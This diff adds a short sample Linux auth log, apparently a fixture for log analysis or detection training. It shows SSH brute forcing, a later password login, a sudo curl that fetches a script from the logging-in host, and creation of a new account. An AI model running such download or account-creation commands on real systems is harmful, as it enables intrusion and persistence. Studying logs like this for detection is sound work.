@@ -1,0 +1,16 @@
+Dec  1 03:12:01 web-01 sshd[2141]: Failed password for invalid user admin from 203.0.113.7 port 52144 ssh2
+Dec  1 03:12:03 web-01 sshd[2143]: Failed password for invalid user test from 203.0.113.7 port 52150 ssh2
+Dec  1 03:12:05 web-01 sshd[2145]: Failed password for invalid user oracle from 203.0.113.7 port 52156 ssh2
+Dec  1 03:12:07 web-01 sshd[2147]: Failed password for root from 203.0.113.7 port 52162 ssh2
+Dec  1 03:12:09 web-01 sshd[2149]: Failed password for root from 203.0.113.7 port 52170 ssh2
+Dec  1 03:12:11 web-01 sshd[2151]: Failed password for invalid user ubuntu from 203.0.113.7 port 52178 ssh2
+Dec  1 07:45:22 web-01 sshd[3012]: Accepted publickey for deploy from 198.51.100.23 port 40031 ssh2: ED25519 SHA256:k3J9...
+Dec  1 07:45:22 web-01 sshd[3012]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Dec  1 09:02:14 web-01 sshd[3550]: Failed password for deploy from 192.0.2.44 port 61022 ssh2
+Dec  1 09:02:19 web-01 sshd[3552]: Failed password for deploy from 192.0.2.44 port 61030 ssh2
+Dec  1 09:02:25 web-01 sshd[3554]: Accepted password for deploy from 192.0.2.44 port 61041 ssh2
+Dec  1 09:02:25 web-01 sshd[3554]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Dec  1 09:03:02 web-01 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/curl -s http://192.0.2.44/x.sh
+Dec  1 09:03:40 web-01 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/sbin/useradd -m -s /bin/bash svc-backup
+Dec  1 09:04:11 web-01 sudo: www-data : user NOT in sudoers ; TTY=pts/0 ; PWD=/var/www ; USER=root ; COMMAND=/bin/bash
+Dec  1 12:30:00 web-01 CRON[4101]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
